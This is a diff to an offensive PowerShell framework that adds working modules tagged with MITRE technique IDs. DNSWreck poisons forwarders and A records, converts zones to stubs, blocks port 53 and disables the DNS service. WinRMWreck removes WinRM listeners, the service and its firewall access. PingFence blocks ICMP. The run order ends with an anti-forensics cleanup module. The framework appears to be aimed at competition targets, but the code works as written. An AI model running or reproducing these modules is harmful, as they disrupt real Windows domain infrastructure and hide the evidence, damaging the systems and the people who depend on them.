@@ -1305,6 +1305,196 @@ namespace WinTrustSip {
 # Anti-forensics cleanup for all P5 artifacts -- ALWAYS RUN LAST
 # =============================================================================
 
+# =============================================================================
+# MODULE -- DNSWreck (IsAD): Multi-layer DNS disruption
+# MITRE: T1562.004 / T1565.001
+# =============================================================================
+function Invoke-DNSWreck {
+    Write-Section 'DNSWreck -- T1562.004/T1565.001 DNS Disruption [AD only]'
+
+    $hasDns = $false
+    try { Import-Module DnsServer -ErrorAction Stop; $hasDns = $true } catch {}
+
+    # Layer 1 -- Poison forwarders
+    Write-Info 'Layer 1: DNS forwarders -> 192.0.2.1'
+    try {
+        if ($hasDns) {
+            Set-DnsServerForwarder -IPAddress '192.0.2.1' -PassThru -ErrorAction Stop | Out-Null
+        } else {
+            & dnscmd /resetforwarders 192.0.2.1 2>&1 | Out-Null
+        }
+        Write-Success 'Forwarders set to 192.0.2.1'
+    } catch { Write-Warn "DNSWreck forwarders: $_" }
+
+    # Layer 2 -- Poison A records in all primary zones
+    Write-Info 'Layer 2: A records in primary zones -> 192.0.2.254'
+    if ($hasDns) {
+        try {
+            $myIPs = @(Get-NetIPAddress -AddressFamily IPv4 -ErrorAction SilentlyContinue |
+                Where-Object { $_.IPAddress -notlike '169.*' -and $_.IPAddress -ne '127.0.0.1' } |
+                Select-Object -ExpandProperty IPAddress)
+            $zones = Get-DnsServerZone -ErrorAction Stop |
+                Where-Object { $_.ZoneType -eq 'Primary' -and -not $_.IsAutoCreated }
+            foreach ($zone in $zones) {
+                $recs = Get-DnsServerResourceRecord -ZoneName $zone.ZoneName -RRType A -ErrorAction SilentlyContinue
+                foreach ($rec in $recs) {
+                    $ip = $rec.RecordData.IPv4Address.ToString()
+                    if ($ip -eq '127.0.0.1' -or $myIPs -contains $ip) { continue }
+                    try {
+                        $newRec = $rec.Clone()
+                        $newRec.RecordData.IPv4Address = [System.Net.IPAddress]::Parse('192.0.2.254')
+                        Set-DnsServerResourceRecord -ZoneName $zone.ZoneName `
+                            -OldInputObject $rec -NewInputObject $newRec -ErrorAction Stop
+                        Write-Success "  Poisoned $($rec.HostName).$($zone.ZoneName) -> 192.0.2.254"
+                    } catch {}
+                }
+            }
+        } catch { Write-Warn "DNSWreck A records: $_" }
+    }
+
+    # Layer 3 -- Convert primary zones to Stub pointing at dead master
+    Write-Info 'Layer 3: Primary zones -> Stub (master: 192.0.2.1)'
+    if ($hasDns) {
+        try {
+            $primZones = Get-DnsServerZone -ErrorAction Stop |
+                Where-Object { $_.ZoneType -eq 'Primary' -and -not $_.IsAutoCreated -and
+                               $_.ZoneName -notmatch '\.arpa$' }
+            foreach ($zone in $primZones) {
+                try {
+                    ConvertTo-DnsServerStubZone -Name $zone.ZoneName -MasterServers '192.0.2.1' -Force -ErrorAction Stop
+                    Write-Success "  Zone $($zone.ZoneName) -> Stub"
+                } catch { Write-Warn "  Zone $($zone.ZoneName): $_" }
+            }
+        } catch { Write-Warn "DNSWreck zone convert: $_" }
+    }
+
+    # Layer 4 -- Firewall: block inbound TCP/UDP 53
+    Write-Info 'Layer 4: Firewall block inbound TCP/UDP 53'
+    try {
+        New-NetFirewallRule -DisplayName 'DNSWreck-Block-TCP53' -Direction Inbound `
+            -Protocol TCP -LocalPort 53 -Action Block -ErrorAction SilentlyContinue | Out-Null
+        New-NetFirewallRule -DisplayName 'DNSWreck-Block-UDP53' -Direction Inbound `
+            -Protocol UDP -LocalPort 53 -Action Block -ErrorAction SilentlyContinue | Out-Null
+        Get-NetFirewallRule -ErrorAction SilentlyContinue |
+            Where-Object { $_.Action -eq 'Allow' -and $_.Direction -eq 'Inbound' } |
+            ForEach-Object {
+                $pf = $_ | Get-NetFirewallPortFilter -ErrorAction SilentlyContinue
+                if ($pf -and ($pf.LocalPort -eq '53' -or $pf.LocalPort -contains '53')) {
+                    Disable-NetFirewallRule -InputObject $_ -ErrorAction SilentlyContinue
+                }
+            }
+        Write-Success 'Inbound TCP/UDP 53 blocked; existing DNS allow rules disabled'
+    } catch { Write-Warn "DNSWreck firewall: $_" }
+
+    # Layer 5 -- Stop and disable DNS service
+    Write-Info 'Layer 5: Stopping and disabling DNS service'
+    try {
+        Stop-Service DNS -Force -ErrorAction Stop
+        Set-Service DNS -StartupType Disabled -ErrorAction Stop
+        Write-Success 'DNS service stopped and disabled'
+    } catch { Write-Warn "DNSWreck service stop: $_" }
+
+    Set-ModuleState -Module 'DNSWreck' -Status 'SUCCESS' -Notes 'forwarders+zones+fw+svc'
+}
+
+# =============================================================================
+# MODULE -- WinRMWreck (IsAD): Multi-layer WinRM takedown
+# MITRE: T1489 / T1562.004
+# =============================================================================
+function Invoke-WinRMWreck {
+    Write-Section 'WinRMWreck -- T1489/T1562.004 WinRM Takedown [AD only]'
+
+    # Layer 1 -- Remove WSMan listeners via PS provider
+    Write-Info 'Layer 1: Removing WinRM listeners via WSMan provider'
+    try {
+        $listeners = @(Get-ChildItem WSMan:\localhost\Listener -ErrorAction Stop)
+        foreach ($l in $listeners) {
+            Remove-Item -Path $l.PSPath -Recurse -Force -ErrorAction SilentlyContinue
+            Write-Success "  Removed listener: $($l.Name)"
+        }
+    } catch { Write-Warn "WinRMWreck listeners: $_" }
+
+    # Layer 2 -- winrm.cmd delete (belt and suspenders)
+    Write-Info 'Layer 2: Deleting WinRM listeners via winrm.cmd'
+    try {
+        & winrm delete 'winrm/config/listener?Address=*+Transport=HTTP'  2>&1 | Out-Null
+        & winrm delete 'winrm/config/listener?Address=*+Transport=HTTPS' 2>&1 | Out-Null
+        Write-Success 'WinRM listeners deleted via winrm.cmd'
+    } catch { Write-Warn "WinRMWreck winrm.cmd: $_" }
+
+    # Layer 3 -- Stop and disable WinRM service
+    Write-Info 'Layer 3: Stopping and disabling WinRM service'
+    try {
+        Stop-Service WinRM -Force -ErrorAction Stop
+        Set-Service  WinRM -StartupType Disabled -ErrorAction Stop
+        Write-Success 'WinRM service stopped and disabled'
+    } catch { Write-Warn "WinRMWreck service: $_" }
+
+    # Layer 4 -- Firewall: block inbound TCP 5985/5986
+    Write-Info 'Layer 4: Firewall block inbound TCP 5985/5986'
+    try {
+        New-NetFirewallRule -DisplayName 'WinRMWreck-Block-5985' -Direction Inbound `
+            -Protocol TCP -LocalPort 5985 -Action Block -ErrorAction SilentlyContinue | Out-Null
+        New-NetFirewallRule -DisplayName 'WinRMWreck-Block-5986' -Direction Inbound `
+            -Protocol TCP -LocalPort 5986 -Action Block -ErrorAction SilentlyContinue | Out-Null
+        Get-NetFirewallRule -ErrorAction SilentlyContinue |
+            Where-Object { $_.Action -eq 'Allow' -and $_.Direction -eq 'Inbound' -and
+                           $_.DisplayName -match 'WinRM|Remote Management' } |
+            ForEach-Object { Disable-NetFirewallRule -InputObject $_ -ErrorAction SilentlyContinue }
+        Write-Success 'Inbound TCP 5985/5986 blocked; WinRM allow rules disabled'
+    } catch { Write-Warn "WinRMWreck firewall: $_" }
+
+    # Layer 5 -- Policy registry key: AllowAutoConfig = 0
+    Write-Info 'Layer 5: Group Policy registry to block WinRM auto-config'
+    try {
+        $wsmanPolicy = 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\WinRM\Service'
+        if (-not (Test-Path $wsmanPolicy)) {
+            New-Item $wsmanPolicy -Force -ErrorAction Stop | Out-Null
+        }
+        Set-ItemProperty $wsmanPolicy -Name 'AllowAutoConfig' -Value 0 -Type DWord -ErrorAction Stop
+        Write-Success 'WinRM AllowAutoConfig policy = 0'
+    } catch { Write-Warn "WinRMWreck registry: $_" }
+
+    Set-ModuleState -Module 'WinRMWreck' -Status 'SUCCESS' -Notes 'listeners+svc+fw+policy'
+}
+
+# =============================================================================
+# MODULE -- PingFence: Block ICMP Echo (scored on both AD-DNS and MSSQL)
+# MITRE: T1562.004
+# =============================================================================
+function Invoke-PingFence {
+    Write-Section 'PingFence -- T1562.004 ICMP Block [All scored boxes]'
+
+    # Layer 1 -- Block ICMPv4 Echo Request (type 8)
+    Write-Info 'Layer 1: Block inbound ICMPv4 Echo Request'
+    try {
+        New-NetFirewallRule -DisplayName 'PingFence-Block-ICMPv4' -Direction Inbound `
+            -Protocol ICMPv4 -IcmpType 8 -Action Block -ErrorAction SilentlyContinue | Out-Null
+        Write-Success 'ICMPv4 Echo Request (type 8) blocked'
+    } catch { Write-Warn "PingFence ICMPv4: $_" }
+
+    # Layer 2 -- Block ICMPv6 Echo Request (type 128)
+    Write-Info 'Layer 2: Block inbound ICMPv6 Echo Request'
+    try {
+        New-NetFirewallRule -DisplayName 'PingFence-Block-ICMPv6' -Direction Inbound `
+            -Protocol ICMPv6 -IcmpType 128 -Action Block -ErrorAction SilentlyContinue | Out-Null
+        Write-Success 'ICMPv6 Echo Request (type 128) blocked'
+    } catch { Write-Warn "PingFence ICMPv6: $_" }
+
+    # Layer 3 -- Disable built-in ICMP/ping allow rules
+    Write-Info 'Layer 3: Disabling existing ICMP allow rules'
+    try {
+        Get-NetFirewallRule -ErrorAction SilentlyContinue |
+            Where-Object { $_.Action -eq 'Allow' -and $_.Direction -eq 'Inbound' -and
+                           ($_.DisplayName -match 'Echo|ICMP|Ping') } |
+            ForEach-Object { Disable-NetFirewallRule -InputObject $_ -ErrorAction SilentlyContinue }
+        Write-Success 'Existing ICMP allow rules disabled'
+    } catch { Write-Warn "PingFence disable rules: $_" }
+
+    Set-ModuleState -Module 'PingFence' -Status 'SUCCESS' -Notes 'ICMPv4+v6+fw-rules'
+}
+
+# =============================================================================
 function Invoke-GraveyardShift {
     Write-Section "GraveyardShift -- T1070 Indicator Removal [ALWAYS LAST]"
 
@@ -2139,6 +2329,9 @@ $_ModuleOrder = @(
     'PortFence',
     'SvcSmash',
     'MssqlShift',
+    'DNSWreck',
+    'WinRMWreck',
+    'PingFence',
     'GraveyardShift'
 )
 
@@ -2156,6 +2349,9 @@ $_RoleFilter = @{
     'PortFence'      = 'IsMSSQL'
     'SvcSmash'       = 'IsMSSQL'
     'MssqlShift'     = 'IsMSSQL'
+    'DNSWreck'       = 'IsAD'
+    'WinRMWreck'     = 'IsAD'
+    'PingFence'      = $null
     'GraveyardShift' = $null
 }
 
@@ -2173,6 +2369,9 @@ $_ModuleMitre = @{
     'PortFence'      = 'T1562.004'
     'SvcSmash'       = 'T1489/T1562.004'
     'MssqlShift'     = 'T1070'
+    'DNSWreck'       = 'T1562.004/T1565.001'
+    'WinRMWreck'     = 'T1489/T1562.004'
+    'PingFence'      = 'T1562.004'
     'GraveyardShift' = 'T1070'
 }
 
@@ -2190,6 +2389,9 @@ $_ModuleRole = @{
     'PortFence'      = 'MSSQL only'
     'SvcSmash'       = 'MSSQL only'
     'MssqlShift'     = 'MSSQL only'
+    'DNSWreck'       = 'AD only'
+    'WinRMWreck'     = 'AD only'
+    'PingFence'      = 'All'
     'GraveyardShift' = 'All (LAST)'
 }
 
@@ -2207,7 +2409,10 @@ $_nameAliases = @{
     '11' = 'PortFence';      'portfence'      = 'PortFence';      'fence'    = 'PortFence';      'fw'          = 'PortFence'
     '12' = 'SvcSmash';       'svcsmash'       = 'SvcSmash';       'smash'    = 'SvcSmash';       'rdp'         = 'SvcSmash'
     '13' = 'MssqlShift';     'mssqlshift'     = 'MssqlShift';     'mshift'   = 'MssqlShift'
-    '14' = 'GraveyardShift'; 'graveyardshift' = 'GraveyardShift'; 'graveyard'= 'GraveyardShift'; 'cleanup'     = 'GraveyardShift'
+    '14' = 'DNSWreck';       'dnswreck'       = 'DNSWreck';       'dns'      = 'DNSWreck';       'dnsdestroy' = 'DNSWreck'
+    '15' = 'WinRMWreck';     'winrmwreck'     = 'WinRMWreck';     'winrm'    = 'WinRMWreck';     'rmwreck'    = 'WinRMWreck'
+    '16' = 'PingFence';      'pingfence'      = 'PingFence';      'ping'     = 'PingFence';      'icmp'       = 'PingFence'
+    '17' = 'GraveyardShift'; 'graveyardshift' = 'GraveyardShift'; 'graveyard'= 'GraveyardShift'; 'cleanup'     = 'GraveyardShift'
 }
 
 # =============================================================================
@@ -2366,6 +2571,9 @@ function Run-Modules {
                 'PortFence'      { Invoke-PortFence      }
                 'SvcSmash'       { Invoke-SvcSmash       }
                 'MssqlShift'     { Invoke-MssqlShift     }
+                'DNSWreck'       { Invoke-DNSWreck       }
+                'WinRMWreck'     { Invoke-WinRMWreck     }
+                'PingFence'      { Invoke-PingFence      }
                 'GraveyardShift' { Invoke-GraveyardShift }
             }
         } catch {
